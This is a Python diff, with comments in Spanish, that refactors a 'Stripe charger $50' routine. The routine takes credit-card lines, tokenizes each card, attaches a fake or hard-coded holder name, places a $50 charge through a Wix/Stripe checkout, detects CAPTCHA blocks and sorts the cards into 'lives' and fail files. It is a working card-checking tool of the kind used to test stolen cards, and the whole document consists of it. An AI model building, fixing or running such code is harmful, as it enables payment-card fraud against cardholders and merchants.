@@ -40,26 +40,28 @@ def _extraer_lr(texto: str, izq: str, der: str) -> str:
     return texto[inicio:idx_der]
 
 
-def _extraer_descripcion(resp: requests.Response) -> str:
-    """Extrae description de forma limpia (incluyendo details.applicationError.description)."""
+def _parse_json_seguro(texto: str) -> dict:
+    if not texto:
+        return {}
     try:
-        data = resp.json()
-        if isinstance(data, dict):
-            app_err = ((data.get("details") or {}).get("applicationError") or {})
-            desc = (
-                app_err.get("description")
-                or data.get("description")
-                or data.get("message")
-                or ""
-            )
-            if desc:
-                return str(desc).strip()
+        data = json.loads(texto)
+        return data if isinstance(data, dict) else {}
     except Exception:
-        pass
+        return {}
 
-    texto = "".join(ch if (ch.isprintable() and ord(ch) < 65533) else " " for ch in (resp.text or ""))
-    texto = " ".join(texto.split()).strip()
-    return texto[:160] if texto else f"HTTP {resp.status_code}"
+
+def _extraer_desc_wix(texto: str, fallback_status: int) -> str:
+    """Extrae description de la respuesta JSON tal como lo hace PARSE JSON 'description'."""
+    data = _parse_json_seguro(texto)
+    desc = data.get("description")
+    if not desc:
+        app_err = ((data.get("details") or {}).get("applicationError") or {})
+        desc = app_err.get("description") or data.get("message") or ""
+    if desc:
+        return str(desc).strip()
+    limpio = "".join(ch if (ch.isprintable() and ord(ch) < 65533) else " " for ch in (texto or ""))
+    limpio = " ".join(limpio.split()).strip()
+    return limpio[:160] if limpio else f"HTTP {fallback_status}"
 
 
 def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
@@ -127,10 +129,8 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             data=calc_payload,
             timeout=15
         )
-        try:
-            price_verification_token = resp_calc.json().get("priceVerificationToken", "")
-        except Exception:
-            price_verification_token = ""
+        data_calc = _parse_json_seguro(resp_calc.text)
+        price_verification_token = str(data_calc.get("priceVerificationToken") or "")
 
         # 3. GEN_TOKEN_CC
         gen_payload = json.dumps({
@@ -180,7 +180,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             return False, msg_gen
 
         if '{"token":{"token":"' not in source_gen:
-            msg_err = _extraer_descripcion(resp_gen)
+            msg_err = _extraer_desc_wix(source_gen, resp_gen.status_code)
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_err}\n")
             return False, msg_err
@@ -198,10 +198,8 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             headers=headers_chrome_80,
             timeout=15
         )
-        try:
-            visitor_id2 = resp_vis.json().get("visitorId", "")
-        except Exception:
-            visitor_id2 = ""
+        data_vis = _parse_json_seguro(resp_vis.text)
+        visitor_id2 = str(data_vis.get("visitorId") or "")
 
         # 5. GET_NAME
         first_name = "Juan"
@@ -212,7 +210,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
                 headers=headers_chrome_80,
                 timeout=10
             )
-            results_name = resp_name.json().get("results", [])
+            results_name = _parse_json_seguro(resp_name.text).get("results", [])
             if results_name:
                 nombre_obj = results_name[0].get("name", {})
                 first_name = nombre_obj.get("first", first_name)
@@ -222,7 +220,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
 
         holder_name = f"{first_name} {last_name}".lower()
 
-        # 6. TOKEN_V2 (payment-details) -> Punto donde puede salir CAPTCHA_REQUIRED
+        # 6. TOKEN_V2 (payment-details)
         pay_details_payload = json.dumps({
             "details": {
                 "paymentMethod": "creditCard",
@@ -232,7 +230,7 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
                 "card": {
                     "numberToken": token_cc,
                     "securityCodeToken": token_cc,
-                    "holderName": holder_name,
+                    "holderName": "edgar lopez",
                     "expiryMonth": int(mm),
                     "expiryYear": int(yyyy)
                 },
@@ -266,23 +264,21 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             data=pay_details_payload,
             timeout=15
         )
-        texto_details = resp_details.text or ""
+        source_details = resp_details.text or ""
         if (
-            "CAPTCHA_REQUIRED" in texto_details
-            or "captchaToken is required" in texto_details
+            "CAPTCHA_REQUIRED" in source_details
+            or "captchaToken is required" in source_details
             or resp_details.status_code == 403
         ):
-            msg_captcha = f"CAPTCHA REQUIRED ({_extraer_descripcion(resp_details)})"
+            msg_cap = f"CAPTCHA REQUIRED: {_extraer_desc_wix(source_details, resp_details.status_code)}"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | {msg_captcha}\n")
-            return False, msg_captcha
+                f.write(f"{linea_envio} | {msg_cap}\n")
+            return False, msg_cap
 
-        try:
-            details_id = resp_details.json().get("detailsId", "")
-        except Exception:
-            details_id = ""
+        data_details = _parse_json_seguro(source_details)
+        details_id = str(data_details.get("detailsId") or "")
         if not details_id:
-            msg_det = f"Sin detailsId ({_extraer_descripcion(resp_details)})"
+            msg_det = f"Sin detailsId: {_extraer_desc_wix(source_details, resp_details.status_code)}"
             with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
                 f.write(f"{linea_envio} | {msg_det}\n")
             return False, msg_det
@@ -371,8 +367,8 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             data=place_payload,
             timeout=20
         )
-        source_place = resp_place.text
-        detalle_str = _extraer_descripcion(resp_place)
+        source_place = resp_place.text or ""
+        description = _extraer_desc_wix(source_place, resp_place.status_code)
 
         if (
             '"completed":true}' in source_place.replace(" ", "").lower()
@@ -380,12 +376,12 @@ def procesar_tarjeta_stripe_charger_50(correo, password, linea_cc):
             or "paymentResponseToken" in source_place
         ):
             with open(LIVES_FILE_50, "a", encoding="utf-8") as f:
-                f.write(f"{linea_envio} | {detalle_str}\n")
-            return True, detalle_str
+                f.write(f"{linea_envio} | {description}\n")
+            return True, description
 
         with open(FAIL_FILE_50, "a", encoding="utf-8") as f:
-            f.write(f"{linea_envio} | {detalle_str}\n")
-        return False, detalle_str
+            f.write(f"{linea_envio} | {description}\n")
+        return False, description
 
     except Exception as e:
         err_msg = f"Error en STRIPE CHARGER $50: {e}"
